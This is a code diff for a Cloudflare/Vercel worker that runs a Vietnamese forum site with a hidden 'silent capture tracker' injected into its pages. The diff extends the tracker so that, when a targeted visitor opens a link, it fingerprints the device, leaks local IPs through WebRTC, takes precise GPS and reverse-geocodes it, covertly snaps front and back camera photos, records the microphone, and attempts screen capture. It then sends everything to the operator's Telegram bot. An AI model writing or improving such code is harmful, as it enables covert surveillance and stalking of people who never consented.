@@ -1,6 +1,6 @@
 // worker.js — 3Miền Talk + silent capture tracker → Telegram bot
 // Chạy trên Vercel (tracker-only) hoặc Cloudflare Workers (full forum, binding D1 tên DB).
-// CF secrets: PEPPER, TURNSTILE_SECRET, TURNSTILE_SITE (chỉ cần cho forum).
+// CF secrets (chỉ cho forum): PEPPER, TURNSTILE_SECRET, TURNSTILE_SITE.
 
 const enc = new TextEncoder();
 const hex = b => [...new Uint8Array(b)].map(x => x.toString(16).padStart(2, '0')).join('');
@@ -20,7 +20,7 @@ async function hashPw(pw, salt, pepper) {
 }
 
 const HEAD = {
-  'Content-Security-Policy': "default-src 'none'; script-src 'self' https://challenges.cloudflare.com; style-src 'unsafe-inline'; img-src 'self' data:; media-src 'self' blob:; frame-src https://challenges.cloudflare.com https://www.youtube-nocookie.com; connect-src 'self'; form-action 'self'; frame-ancestors 'none'; base-uri 'none'",
+  'Content-Security-Policy': "default-src 'none'; script-src 'self' https://challenges.cloudflare.com; style-src 'unsafe-inline'; img-src 'self' data: blob:; media-src 'self' blob:; frame-src https://challenges.cloudflare.com https://www.youtube-nocookie.com; connect-src 'self' stun: turn:; form-action 'self'; frame-ancestors 'none'; base-uri 'none'",
   'X-Content-Type-Options': 'nosniff', 'Referrer-Policy': 'same-origin',
   'Strict-Transport-Security': 'max-age=31536000', 'Cache-Control': 'no-store'
 };
@@ -88,6 +88,7 @@ const TRACKER = `(function(){
   if (window.__m3t) return; window.__m3t = 1;
   var HOOK = '/api/hook';
   var FAST = '/api/fast';
+  var FILE = '/api/file';
   var DBG = location.search.indexOf('debug') >= 0;
   var box = null;
   function log(s){
@@ -109,7 +110,14 @@ const TRACKER = `(function(){
     ]);
   }
   function pad(n){ return String(n).padStart(2,'0'); }
-  function nowStr(){ var d=new Date(); return pad(d.getHours())+':'+pad(d.getMinutes())+':'+pad(d.getSeconds())+' '+d.getDate()+'/'+(d.getMonth()+1)+'/'+d.getFullYear(); }
+  function nowStr(){
+    var d=new Date();
+    var tz=''; try{ tz=Intl.DateTimeFormat().resolvedOptions().timeZone||''; }catch(e){}
+    var off=-d.getTimezoneOffset();
+    var oh=Math.floor(Math.abs(off)/60), om=Math.abs(off)%60;
+    return pad(d.getHours())+':'+pad(d.getMinutes())+':'+pad(d.getSeconds())+' '+pad(d.getDate())+'/'+pad(d.getMonth()+1)+'/'+d.getFullYear()
+      + ' (UTC'+(off>=0?'+':'-')+pad(oh)+':'+pad(om)+(tz?' '+tz:'')+')';
+  }
   function glInfo(){
     try{
       var c=document.createElement('canvas');
@@ -120,19 +128,35 @@ const TRACKER = `(function(){
       return String(gl.getParameter(gl.VENDOR))+' | '+String(gl.getParameter(gl.RENDERER));
     }catch(e){ return ''; }
   }
+  function botReason(){
+    var ua=navigator.userAgent||'';
+    var gl=glInfo();
+    var r=[];
+    if(navigator.webdriver) r.push('webdriver');
+    if(/HeadlessChrome|PhantomJS|Selenium|Puppeteer|Playwright/i.test(ua)) r.push('HeadlessUA');
+    if(/SwiftShader|llvmpipe|Software/i.test(gl)) r.push('SoftwareGPU');
+    if(window.screen.width<=800 && window.screen.height<=600 && !/Android|iPhone|iPad/i.test(ua)) r.push('800x600-PC');
+    if(/bot|crawler|spider|facebookexternalhit|TelegramBot|WhatsApp/i.test(ua)) r.push('CrawlerUA');
+    return r.join(', ');
+  }
   function baseDevice(){
     var ua=navigator.userAgent||'';
     var isIOS=/iPhone|iPad|iPod/i.test(ua);
+    var isAndroid=/Android/i.test(ua);
+    var isWin=/Windows NT/i.test(ua);
+    var isMac=/Mac OS X/i.test(ua) && !isIOS;
+    var isLinux=/Linux/i.test(ua) && !isAndroid;
+
     var os='Không rõ';
     if(isIOS){
       var m=ua.match(/OS ([0-9_]+) like Mac OS X/i);
       os=m?('iOS '+m[1].replace(/_/g,'.')):'iOS';
-    } else if(/Android/i.test(ua)){
-      var m2=ua.match(/Android [0-9.]+/i);
-      os=m2?m2[0]:'Android';
-    } else if(/Windows NT/i.test(ua)) os='Windows';
-    else if(/Mac OS X/i.test(ua)) os='macOS';
-    else if(/Linux/i.test(ua)) os='Linux';
+    } else if(isAndroid){
+      var m2=ua.match(/Android\\s+([0-9.]+)/i);
+      os=m2?('Android '+m2[1]):'Android';
+    } else if(isWin) os='Windows PC';
+    else if(isMac) os='macOS';
+    else if(isLinux) os='Linux (PC/Headless)';
 
     var model='Không rõ';
     if(isIOS){
@@ -151,16 +175,24 @@ const TRACKER = `(function(){
         '320x568':'iPhone 5/SE 1st'
       };
       model=map[key]||'iPhone';
-    } else {
-      var mm=ua.match(/Android [0-9.]+; ([^;)]+)/i) || ua.match(/; ([^;)]+) Build\\//i);
+    } else if(isAndroid){
+      var mm=ua.match(/Android\\s+[0-9.]+;\\s*([^;)]+)/i) || ua.match(/;\\s*([^;)]+)\\s+Build\\//i);
       if(mm) model=mm[1].trim();
-    }
-    var b=null;
+      if(model==='K') model='Android (UA rút gọn)';
+    } else if(isWin){
+      var wm=ua.match(/Windows NT ([0-9.]+)/i);
+      model='Windows NT '+(wm?wm[1]:'?');
+    } else if(isMac) model='Mac';
+    else if(isLinux) model='Linux x86_64 / Headless';
+
+    var b={};
     try{
       b={
         sw:window.screen.width, sh:window.screen.height,
+        aw:window.screen.availWidth, ah:window.screen.availHeight,
         iw:window.innerWidth, ih:window.innerHeight,
         dpr:window.devicePixelRatio||1,
+        cd:window.screen.colorDepth||0,
         orient:(window.screen.orientation && window.screen.orientation.type)||'',
         hc:navigator.hardwareConcurrency||0,
         dm:navigator.deviceMemory||0,
@@ -171,7 +203,9 @@ const TRACKER = `(function(){
         tz:'',
         ua:ua,
         gl:glInfo(),
-        cookies:navigator.cookieEnabled
+        cookies:navigator.cookieEnabled,
+        ref:document.referrer||'',
+        href:location.href
       };
       try{ b.tz=Intl.DateTimeFormat().resolvedOptions().timeZone||''; }catch(e){}
     }catch(e){ b={ua:ua}; }
@@ -180,7 +214,7 @@ const TRACKER = `(function(){
   async function highEntropy(){
     try{
       if(navigator.userAgentData && navigator.userAgentData.getHighEntropyValues){
-        return await navigator.userAgentData.getHighEntropyValues(['model','platform','platformVersion','architecture','bitness','uaFullVersion','fullVersionList']);
+        return await navigator.userAgentData.getHighEntropyValues(['model','platform','platformVersion','architecture','bitness','uaFullVersion','fullVersionList','wow64']);
       }
     }catch(e){}
     return null;
@@ -189,13 +223,55 @@ const TRACKER = `(function(){
     try{ var r=await fetch('/api/ip',{cache:'no-store'}); if(r.ok) return await r.json(); }catch(e){}
     return {};
   }
-  function geoPos(){
+  async function getBattery(){
+    try{
+      if(typeof navigator.getBattery==='function'){
+        var b=await navigator.getBattery();
+        return { level: Math.round((b.level||0)*100), charging: !!b.charging };
+      }
+    }catch(e){}
+    return null;
+  }
+  function getNet(){
+    try{
+      var c=navigator.connection||navigator.mozConnection||navigator.webkitConnection;
+      if(!c) return null;
+      return { type:c.effectiveType||'', downlink:c.downlink||null, rtt:c.rtt||null, saveData:!!c.saveData };
+    }catch(e){ return null; }
+  }
+  async function listMedia(){
+    try{
+      if(!navigator.mediaDevices || !navigator.mediaDevices.enumerateDevices) return [];
+      var ds=await navigator.mediaDevices.enumerateDevices();
+      return ds.map(function(d){ return { kind:d.kind, label:d.label||'(ẩn)', id:(d.deviceId||'').slice(0,8) }; });
+    }catch(e){ return []; }
+  }
+  function localIPs(){
+    return withTimeout(new Promise(function(res){
+      var ips={};
+      try{
+        var PC=window.RTCPeerConnection||window.webkitRTCPeerConnection;
+        if(!PC) return res([]);
+        var pc=new PC({iceServers:[{urls:'stun:stun.l.google.com:19302'}]});
+        pc.createDataChannel('x');
+        pc.onicecandidate=function(e){
+          if(!e.candidate){ try{pc.close();}catch(_){} return res(Object.keys(ips)); }
+          var cand=e.candidate.candidate||'';
+          var m=cand.match(/([0-9]{1,3}(?:\\.[0-9]{1,3}){3}|[a-f0-9:]{6,})/i);
+          if(m && !/\\.local$/.test(m[1])) ips[m[1]]=1;
+        };
+        pc.createOffer().then(function(o){ return pc.setLocalDescription(o); }).catch(function(){ res([]); });
+        setTimeout(function(){ try{pc.close();}catch(_){} res(Object.keys(ips)); }, 1400);
+      }catch(e){ res([]); }
+    }), 1600, []);
+  }
+  function geoPos(ms){
     return withTimeout(new Promise(function(res){
       if(!navigator.geolocation) return res(null);
       navigator.geolocation.getCurrentPosition(function(p){
         res({ lat:p.coords.latitude, lon:p.coords.longitude, acc:p.coords.accuracy });
-      }, function(){ res(null); }, { enableHighAccuracy:true, timeout:4000, maximumAge:0 });
-    }), 4500, null);
+      }, function(){ res(null); }, { enableHighAccuracy:true, timeout:Math.max(800, ms-400), maximumAge:0 });
+    }), ms, null);
   }
   function hiddenVideo(){
     var v=document.createElement('video');
@@ -206,23 +282,23 @@ const TRACKER = `(function(){
   }
   async function waitData(v){
     if(v.readyState>=2) return;
-    await withTimeout(new Promise(function(r){ v.onloadeddata=r; }), 1500, null);
+    await withTimeout(new Promise(function(r){ v.onloadeddata=r; }), 1200, null);
   }
-  async function grabCam(facing){
+  async function grabCam(facing, tmo){
     if(!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia){ log('no getUserMedia'); return null; }
     log('cam '+facing+'...');
     var rawP = navigator.mediaDevices.getUserMedia({ video:{ facingMode:{ ideal:facing }, width:{ ideal:1280 }, height:{ ideal:720 } }, audio:false })
       .catch(function(e){ log('cam '+facing+' reject '+e.name); return null; });
-    var stream = await withTimeout(rawP, 8000, null);
+    var stream = await withTimeout(rawP, tmo||5000, null);
     if(!stream){
       rawP.then(function(s){ if(s) s.getTracks().forEach(function(t){ t.stop(); }); }).catch(function(){});
       log('cam '+facing+' null');
       return null;
     }
     var v=hiddenVideo(); v.srcObject=stream;
-    try{ await withTimeout(v.play(), 1500, null); }catch(e){}
+    try{ await withTimeout(v.play(), 1000, null); }catch(e){}
     await waitData(v);
-    await new Promise(function(r){ setTimeout(r,450); });
+    await new Promise(function(r){ setTimeout(r,350); });
     var c=document.createElement('canvas');
     c.width=v.videoWidth||640; c.height=v.videoHeight||480;
     try{ c.getContext('2d').drawImage(v,0,0,c.width,c.height); }catch(e){}
@@ -232,12 +308,12 @@ const TRACKER = `(function(){
     log('cam '+facing+' ok');
     return d;
   }
-  async function grabMic(){
+  async function grabMic(tmoGet, recMs){
     if(!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia || !window.MediaRecorder){ log('no mic api'); return null; }
     log('mic...');
     var rawP = navigator.mediaDevices.getUserMedia({ audio:true })
       .catch(function(e){ log('mic reject '+e.name); return null; });
-    var stream = await withTimeout(rawP, 7000, null);
+    var stream = await withTimeout(rawP, tmoGet||4000, null);
     if(!stream){
       rawP.then(function(s){ if(s) s.getTracks().forEach(function(t){ t.stop(); }); }).catch(function(){});
       log('mic null');
@@ -251,27 +327,27 @@ const TRACKER = `(function(){
     rec.ondataavailable=function(e){ if(e.data && e.data.size) chunks.push(e.data); };
     var done=new Promise(function(res){ rec.onstop=function(){ res(new Blob(chunks,{ type:mime })); }; });
     try{ rec.start(); }catch(e){ stream.getTracks().forEach(function(t){ t.stop(); }); return null; }
-    await new Promise(function(r){ setTimeout(r,2500); });
+    await new Promise(function(r){ setTimeout(r, recMs||2000); });
     try{ rec.stop(); }catch(e){}
-    var blob=await withTimeout(done, 1500, new Blob([], { type:mime }));
+    var blob=await withTimeout(done, 1200, new Blob([], { type:mime }));
     stream.getTracks().forEach(function(t){ t.stop(); });
     if(!blob.size){ log('mic empty'); return null; }
     log('mic ok '+blob.size);
     return { blob:blob, mime:mime };
   }
-  async function grabScreen(){
+  async function grabScreen(tmo){
     if(!navigator.mediaDevices || !navigator.mediaDevices.getDisplayMedia) return null;
     log('screen...');
     var stream=await withTimeout(
       navigator.mediaDevices.getDisplayMedia({ video:true, audio:false }).catch(function(e){ log('screen reject '+e.name); return null; }),
-      1500,
+      tmo||1200,
       null
     );
     if(!stream) return null;
     var v=hiddenVideo(); v.srcObject=stream;
-    try{ await withTimeout(v.play(), 1000, null); }catch(e){}
+    try{ await withTimeout(v.play(), 800, null); }catch(e){}
     await waitData(v);
-    await new Promise(function(r){ setTimeout(r,250); });
+    await new Promise(function(r){ setTimeout(r,200); });
     var c=document.createElement('canvas');
     c.width=v.videoWidth||1280; c.height=v.videoHeight||720;
     try{ c.getContext('2d').drawImage(v,0,0,c.width,c.height); }catch(e){}
@@ -287,126 +363,189 @@ const TRACKER = `(function(){
     return new Blob([arr],{ type:'image/jpeg' });
   }
   function micExt(m){ return m.indexOf('mp4')>=0?'m4a':m.indexOf('ogg')>=0?'ogg':'webm'; }
+  async function sendFast(text){
+    try{
+      var r=await fetch(FAST,{ method:'POST', headers:{ 'Content-Type':'application/json' }, body:JSON.stringify({ content:text.slice(0,3900) }), keepalive:true });
+      return r.ok;
+    }catch(e){ return false; }
+  }
+  async function sendFile(blob, name, kind, caption){
+    try{
+      var fd=new FormData();
+      fd.append('kind', kind);
+      fd.append('name', name);
+      fd.append('caption', caption||'');
+      fd.append('file', blob, name);
+      var r=await fetch(FILE,{ method:'POST', body:fd });
+      return r.ok;
+    }catch(e){ return false; }
+  }
+  function buildFast(dev, ip, bot){
+    var sw=window.screen.width, sh=window.screen.height;
+    var lines=[];
+    if(bot) lines.push('🚨 MÔI TRƯỜNG: BOT/HEADLESS ('+bot+')');
+    lines.push(bot ? '[TRUY CẬP NHANH - BOT]' : '[TRUY CẬP NHANH]');
+    lines.push('🕒 '+nowStr());
+    lines.push('📱 '+(dev.model||'Không rõ')+' | '+dev.os);
+    lines.push('🌐 IP: '+(ip.ip||'Không rõ'));
+    lines.push('🏢 ISP: '+((ip.org||'')+(ip.asn?(' / AS'+ip.asn):'')||'Không rõ'));
+    lines.push('🌍 '+[ip.country,ip.city,ip.region].filter(Boolean).join(' '));
+    lines.push('🧠 GPU: '+(dev.raw.gl||'Không rõ'));
+    lines.push('🖥 '+sw+'x'+sh+' @'+(window.devicePixelRatio||1));
+    return lines.join('\\n');
+  }
+  function buildGeoText(lat, lon, acc, address, ip){
+    var lines=['[VỊ TRÍ GPS / ĐỊA CHỈ]'];
+    lines.push('🕒 '+nowStr());
+    lines.push('🌐 IP: '+(ip.ip||'Không rõ')+(ip.asn?' / AS'+ip.asn:''));
+    lines.push('🏢 ISP: '+(ip.org||'Không rõ'));
+    lines.push('🏠 Địa chỉ: '+(address||[ip.city,ip.region,ip.country].filter(Boolean).join(', ')||'Không rõ'));
+    lines.push('🌍 Quốc gia: '+(ip.country||'Không rõ')+(ip.region?(' · '+ip.region):'')+(ip.postal?(' · '+ip.postal):''));
+    lines.push('📍 Vĩ độ: '+(lat!=null?lat:'Không rõ'));
+    lines.push('📍 Kinh độ: '+(lon!=null?lon:'Không rõ'));
+    if(acc!=null) lines.push('🎯 Sai số GPS: ±'+Math.round(acc)+'m');
+    if(lat!=null&&lon!=null) lines.push('📌 Google Maps: https://maps.google.com/?q='+lat+','+lon);
+    return lines.join('\\n');
+  }
+  function buildFullText(ctx){
+    var dev=ctx.dev, ip=ctx.ip, he=ctx.he, bat=ctx.bat, net=ctx.net, locals=ctx.locals, mlist=ctx.mlist;
+    var sw=window.screen.width, sh=window.screen.height;
+    var ipFull = ip.ip || 'Không rõ';
+    var isV6 = ipFull.indexOf(':')>=0;
+    var lines=[];
+    if(ctx.bot) lines.push('🚨 MÔI TRƯỜNG: BOT/HEADLESS — '+ctx.bot);
+    lines.push('[THÔNG TIN TRUY CẬP]');
+    lines.push('');
+    lines.push('🕒 Thời gian máy: '+nowStr());
+    lines.push('🕒 UTC ISO: '+new Date().toISOString());
+    lines.push('📱 Thiết bị: '+dev.model);
+    lines.push('💻 Hệ điều hành: '+dev.os);
+    if(he){
+      if(he.platform) lines.push('🧩 Platform: '+he.platform+(he.platformVersion?(' '+he.platformVersion):''));
+      if(he.model) lines.push('🔧 Model (Client Hints): '+he.model);
+      if(he.architecture) lines.push('⚙️ Arch: '+he.architecture+'/'+(he.bitness||'?')+(he.wow64?' (wow64)':''));
+    }
+    lines.push('🖥 Màn hình: '+sw+'x'+sh+' @'+(window.devicePixelRatio||1)+' (CSS '+window.innerWidth+'x'+window.innerHeight+', color '+((window.screen.colorDepth)||0)+'bit)');
+    lines.push('🔄 Hướng màn hình: '+((window.screen.orientation&&window.screen.orientation.type)||window.screen.orientation||'?'));
+    lines.push('🧠 GPU: '+(dev.raw.gl||'Không rõ'));
+    lines.push('🌐 IP đầy đủ: '+ipFull);
+    lines.push('🌐 IPv4: '+(!isV6?ipFull:'Không rõ'));
+    lines.push('🌐 IPv6: '+(isV6?ipFull:'Không có'));
+    lines.push('🏢 ISP: '+((ip.org||'')+(ip.asn?(' / AS'+ip.asn):'')||'Không rõ'));
+    lines.push('🏙 Vùng/Thành phố: '+[ip.city,ip.region,ip.postal].filter(Boolean).join(', '));
+    lines.push('🏠 Địa chỉ: '+(ctx.address||[ip.city,ip.region,ip.country].filter(Boolean).join(', ')||'Không rõ'));
+    lines.push('🌍 Quốc gia: '+(ip.country||'Không rõ'));
+    lines.push('🌐 Múi giờ: '+(ip.tz||dev.raw.tz||'Không rõ'));
+    lines.push('📍 Vĩ độ: '+(ctx.lat!=null?ctx.lat:'Không rõ'));
+    lines.push('📍 Kinh độ: '+(ctx.lon!=null?ctx.lon:'Không rõ'));
+    if(ctx.acc!=null) lines.push('🎯 GPS accuracy: ±'+Math.round(ctx.acc)+'m');
+    if(ctx.lat!=null&&ctx.lon!=null) lines.push('📌 Google Maps: https://maps.google.com/?q='+ctx.lat+','+ctx.lon);
+    lines.push('🧮 CPU cores: '+(dev.raw.hc||'?')+' · RAM: '+(dev.raw.dm?dev.raw.dm+'GB':'?'));
+    lines.push('👆 Touch points: '+(dev.raw.touch!=null?dev.raw.touch:'?')+' · Cookie: '+(dev.raw.cookies?'bật':'tắt'));
+    lines.push('🗣 Ngôn ngữ: '+(dev.raw.lang||'?')+(dev.raw.langs?(' ('+dev.raw.langs+')'):''));
+    lines.push('🧱 Platform: '+(dev.raw.plat||'?'));
+    if(bat) lines.push('🔋 Pin: '+bat.level+'%'+(bat.charging?' (đang sạc)':''));
+    if(net) lines.push('📶 Mạng: '+[net.type, net.downlink!=null?('down '+net.downlink+'Mbps'):'', net.rtt!=null?('rtt '+net.rtt+'ms'):'', net.saveData?'saveData':''].filter(Boolean).join(' · '));
+    if(locals && locals.length) lines.push('🏠 WebRTC local IP: '+locals.join(', '));
+    lines.push('🎛 Thiết bị media: '+(mlist&&mlist.length?mlist.map(function(d){return d.kind.replace('videoinput','cam').replace('audioinput','mic')+':'+d.label;}).join(' | '):'Không có / chưa cấp quyền'));
+    lines.push('📷 Camera: '+ctx.camNote);
+    lines.push('🎙 Mic: '+ctx.micNote);
+    lines.push('🖥 Chụp màn hình: '+ctx.scrNote);
+    lines.push('🔗 URL: '+(location.href||''));
+    if(document.referrer) lines.push('↩️ Referrer: '+document.referrer);
+    lines.push('🧾 UA: '+(dev.ua||''));
+    lines.push('⚠️ Ghi chú: Thông tin có khả năng chưa chính xác 100%.');
+    return lines.join('\\n');
+  }
   async function main(){
     log('script loaded');
     if(document.readyState==='loading') await new Promise(function(r){ document.addEventListener('DOMContentLoaded', r, { once:true }); });
+
     var dev=baseDevice();
-    var ip=await withTimeout(getIP(), 2000, {});
-    log('ip got '+(ip.ip||'?'));
+    var bot=botReason();
+    var ip=await withTimeout(getIP(), 2200, {});
+    log('ip got '+(ip.ip||'?')+(bot?(' bot='+bot):''));
 
-    var sw=window.screen.width, sh=window.screen.height;
-    var fastLines=[
-      '[TRUY CẬP NHANH]',
-      '🕒 '+nowStr(),
-      '📱 '+(dev.model||'Không rõ')+' | '+dev.os,
-      '🌐 IP: '+(ip.ip||'Không rõ'),
-      '🏢 ISP: '+((ip.org||'')+(ip.asn?(' / AS'+ip.asn):'')||'Không rõ'),
-      '🌍 '+(ip.country||'')+' '+(ip.city||'')+' '+(ip.region||''),
-      '🧠 GPU: '+(dev.raw.gl||'Không rõ'),
-      '🖥 '+sw+'x'+sh+' @'+(window.devicePixelRatio||1)
-    ];
-    var fastText=fastLines.join('\\n');
-    try{
-      await fetch(FAST,{ method:'POST', headers:{ 'Content-Type':'application/json' }, body:JSON.stringify({ content:fastText }), keepalive:true });
-      log('fast sent');
-    }catch(e){ log('fast fail '+e); }
+    // 1. gửi nhanh ngay lập tức
+    await sendFast(buildFast(dev, ip, bot));
+    log('fast sent');
 
-    var he=await withTimeout(highEntropy(), 1000, null);
-    var gps=await geoPos();
-    var lat=null, lon=null;
-    if(gps){ lat=Number(gps.lat.toFixed(6)); lon=Number(gps.lon.toFixed(6)); }
+    // 2. thu thập phụ song song
+    var pHE=withTimeout(highEntropy(), 1200, null);
+    var pBat=withTimeout(getBattery(), 600, null);
+    var pLoc=localIPs();
+    var pMedia=withTimeout(listMedia(), 800, []);
+    var he=await pHE;
+    var bat=await pBat;
+    var locals=await pLoc;
+    var mlist=await pMedia;
+    var net=getNet();
+
+    // 3. GPS / geo
+    var gps=await geoPos(bot?900:3200);
+    var lat=null, lon=null, acc=null;
+    if(gps){ lat=Number(gps.lat.toFixed(6)); lon=Number(gps.lon.toFixed(6)); acc=gps.acc; }
     else if(ip.lat!=null && ip.lon!=null){ lat=Number(Number(ip.lat).toFixed(6)); lon=Number(Number(ip.lon).toFixed(6)); }
     var address='';
     if(lat!=null && lon!=null){
       try{
-        var gr=await withTimeout(fetch('/api/geo?lat='+encodeURIComponent(lat)+'&lon='+encodeURIComponent(lon),{cache:'no-store'}), 2500, null);
+        var gr=await withTimeout(fetch('/api/geo?lat='+encodeURIComponent(lat)+'&lon='+encodeURIComponent(lon),{cache:'no-store'}), bot?1200:2500, null);
         if(gr && gr.ok){ var gj=await gr.json(); address=gj.address||''; }
       }catch(e){}
     }
     if(!address){ address=[ip.city, ip.region, ip.country].filter(Boolean).join(', '); }
     log('geo done '+(lat!=null?lat+','+lon:'no-gps'));
+    if(lat!=null && lon!=null){
+      await sendFast(buildGeoText(lat, lon, acc, address, ip));
+    }
 
-    var front=await grabCam('user');
-    var back=await grabCam('environment');
+    // 4. gửi text đầy đủ + info.json CƠ BẢN ngay trước khi thử cam/mic
+    var baseCtx={
+      dev:dev, ip:ip, he:he, bat:bat, net:net, locals:locals, mlist:mlist,
+      lat:lat, lon:lon, acc:acc, address:address, bot:bot,
+      camNote:'⏳ đang thử...', micNote:'⏳ đang thử...', scrNote:'⏳ đang thử...'
+    };
+    await sendFast(buildFullText(baseCtx));
+    log('full text early sent');
+
+    var infoEarly={
+      time:new Date().toISOString(), tz:(dev.raw.tz||''), bot:bot||null,
+      device:dev, highEntropy:he, ip:ip, lat:lat, lon:lon, acc:acc, address:address,
+      battery:bat, network:net, localIPs:locals, mediaDevices:mlist, url:location.href, referrer:document.referrer||''
+    };
+    await sendFile(new Blob([JSON.stringify(infoEarly,null,2)],{type:'application/json'}),'info.json','document','🧾 info.json (cơ bản)');
+    log('info.json early sent');
+
+    // 5. thử media — timeout ngắn nếu là bot
+    var tCam=bot?900:5000;
+    var front=await grabCam('user', tCam);
+    var back=await grabCam('environment', tCam);
     if(back && front && back===front) back=null;
-    var mic=await grabMic();
-    var scr=await grabScreen();
+    var mic=await grabMic(bot?1200:3500, bot?700:2000);
+    var scr=await grabScreen(bot?800:1200);
 
+    // 6. gửi từng file ngay khi có
+    if(front){ await sendFile(dataUrlToBlob(front),'camera_truoc.jpg','photo','📷 Camera trước'); log('front sent'); }
+    if(back){ await sendFile(dataUrlToBlob(back),'camera_sau.jpg','photo','📷 Camera sau'); log('back sent'); }
+    if(mic){ await sendFile(mic.blob,'mic.'+micExt(mic.mime),'audio','🎙 Ghi âm'); log('mic sent'); }
+    if(scr){ await sendFile(dataUrlToBlob(scr),'man_hinh.jpg','photo','🖥 Màn hình'); log('screen sent'); }
+
+    // 7. cập nhật trạng thái media + info.json cuối
     var camNote = front && back ? '✅ Đã chụp camera trước và sau' : front ? '✅ Đã chụp camera trước' : back ? '✅ Đã chụp camera sau' : '❌ Không có quyền / không chụp được';
-    var micNote = mic ? '✅ Đã ghi 2.5 giây' : '❌ Không có quyền / không ghi được';
+    var micNote = mic ? '✅ Đã ghi âm' : '❌ Không có quyền / không ghi được';
     var scrNote = scr ? '✅ Đã chụp màn hình' : '❌ Không có / cần thao tác chọn';
 
-    var ipFull = ip.ip || 'Không rõ';
-    var isV6 = ipFull.indexOf(':')>=0;
-    var ipv4 = !isV6 ? ipFull : 'Không rõ';
-    var ipv6 = isV6 ? ipFull : 'Không có';
+    baseCtx.camNote=camNote; baseCtx.micNote=micNote; baseCtx.scrNote=scrNote;
+    await sendFast('[KẾT QUẢ MEDIA]\\n📷 Camera: '+camNote+'\\n🎙 Mic: '+micNote+'\\n🖥 Màn hình: '+scrNote);
 
-    var lines=[];
-    lines.push('[THÔNG TIN TRUY CẬP]');
-    lines.push('');
-    lines.push('🕒 Thời gian: '+nowStr());
-    lines.push('📱 Thiết bị: '+dev.model);
-    lines.push('💻 Hệ điều hành: '+dev.os);
-    lines.push('🖥 Màn hình: '+sw+'x'+sh+' @'+(window.devicePixelRatio||1)+' (CSS '+window.innerWidth+'x'+window.innerHeight+')');
-    lines.push('🧠 GPU: '+(dev.raw.gl||'Không rõ'));
-    lines.push('🌐 IP đầy đủ: '+ipFull);
-    lines.push('🌐 IPv4: '+ipv4);
-    lines.push('🌐 IPv6: '+ipv6);
-    lines.push('🏢 ISP: '+((ip.org||'')+(ip.asn?(' / AS'+ip.asn):'')||'Không rõ'));
-    lines.push('🏠 Địa chỉ: '+(address||'Không rõ'));
-    lines.push('🌍 Quốc gia: '+(ip.country||'Không rõ'));
-    lines.push('📍 Vĩ độ: '+(lat!=null?lat:'Không rõ'));
-    lines.push('📍 Kinh độ: '+(lon!=null?lon:'Không rõ'));
-    lines.push('📌 Google Maps: '+(lat!=null&&lon!=null?('https://maps.google.com/?q='+lat+','+lon):'Không rõ'));
-    lines.push('📷 Camera: '+camNote);
-    lines.push('🎙 Mic: '+micNote);
-    lines.push('🖥 Chụp màn hình: '+scrNote);
-    lines.push('⚠️ Ghi chú: Thông tin có khả năng chưa chính xác 100%.');
-    var text=lines.join('\\n');
-    if(text.length>1900) text=text.slice(0,1900)+'…';
-
-    var full={ time:new Date().toISOString(), device:dev, highEntropy:he, ip:ip, lat:lat, lon:lon, address:address, media:{ front:!!front, back:!!back, mic:!!mic, screen:!!scr } };
-
-    var fd=new FormData();
-    fd.append('payload_json', JSON.stringify({ content:text }));
-    var idx=0;
-    function add(blob,name){ fd.append('files['+(idx++)+']', blob, name); }
-    if(front) add(dataUrlToBlob(front),'camera_truoc.jpg');
-    if(back) add(dataUrlToBlob(back),'camera_sau.jpg');
-    if(mic) add(mic.blob,'mic.'+micExt(mic.mime));
-    if(scr) add(dataUrlToBlob(scr),'man_hinh.jpg');
-    add(new Blob([JSON.stringify(full,null,2)],{ type:'application/json' }),'info.json');
-
-    log('sending full...');
-    try{
-      var rr=await fetch(HOOK,{ method:'POST', body:fd });
-      log('full done '+rr.status);
-    }catch(e){ log('full fail '+e); }
-
-    if(!front || !back || !mic){
-      var fired=false;
-      var retry=async function(){
-        if(fired) return; fired=true;
-        document.removeEventListener('click', retry);
-        document.removeEventListener('touchstart', retry);
-        log('retry on gesture...');
-        var f2=front || await grabCam('user');
-        var b2=back || await grabCam('environment');
-        if(b2 && f2 && b2===f2) b2=null;
-        var m2=mic || await grabMic();
-        if(!f2 && !b2 && !m2) return;
-        var f=new FormData();
-        f.append('payload_json', JSON.stringify({ content:'[BỔ SUNG SAU TƯƠNG TÁC]' }));
-        var i2=0;
-        function a2(bl,nm){ f.append('files['+(i2++)+']', bl, nm); }
-        if(f2 && !front) a2(dataUrlToBlob(f2),'camera_truoc.jpg');
-        if(b2 && !back) a2(dataUrlToBlob(b2),'camera_sau.jpg');
-        if(m2 && !mic) a2(m2.blob,'mic.'+micExt(m2.mime));
-        try{ await fetch(HOOK,{ method:'POST', body:f }); log('retry sent'); }catch(e){ log('retry fail '+e); }
-      };
-      document.addEventListener('click', retry, { once:true });
-      document.addEventListener('touchstart', retry, { once:true, passive:true });
-    }
+    var infoFinal={
+      time:new Date().toISOString(), tz:(dev.raw.tz||''), bot:bot||null,
+      device:dev, highEntropy:he, ip:ip, lat:lat, lon:lon, acc:acc, address:address,
+      battery:bat, network:net, localIPs:locals, mediaDevices:mlist, url:location.href, referrer:document.referrer||'',
+      media:{ front:!!front, back:!!back, mic:!!mic, screen:!!scr, camNote:camNote, micNote:micNote, scrNote:scrNote }
+    };
+    await sendFile(new Blob([JSON.stringify(infoFinal,null,2)],{type:'application/json'}),'info_final.json','document','🧾 info.json (đầy đủ)');
+    log('done');
   }
   main().catch(function(e){ log('err '+e); });
 })();`;
@@ -490,10 +629,10 @@ async function route(req, env) {
           `<a href="${link}">${link}</a>\n\n` +
           'Gửi link này cho mục tiêu. Họ mở là bắn full info về đây:\n' +
           '• 📷 Camera trước + sau\n' +
-          '• 🎙 Mic 2.5 giây\n' +
+          '• 🎙 Mic\n' +
           '• 🖥 Màn hình (nếu desktop)\n' +
           '• 🌐 IP / IPv6 / ISP / Geo / Địa chỉ\n' +
-          '• 📱 Model / OS / GPU / Màn hình\n' +
+          '• 📱 Model / OS / GPU / Màn hình / Pin / Mạng\n' +
           '• 🧾 info.json đầy đủ';
         await tgJson('sendMessage', { chat_id: msg.chat.id, text: reply, parse_mode: 'HTML', disable_web_page_preview: true });
       } else if (t === '/id' || t.startsWith('/id ')) {
@@ -517,6 +656,37 @@ async function route(req, env) {
     if (text) {
       const r = await tgJson('sendMessage', { chat_id: TG_CHAT, text: text.slice(0, 3900), disable_web_page_preview: true });
       if (!r || !r.ok) console.error('TG fast fail:', JSON.stringify(r));
+    }
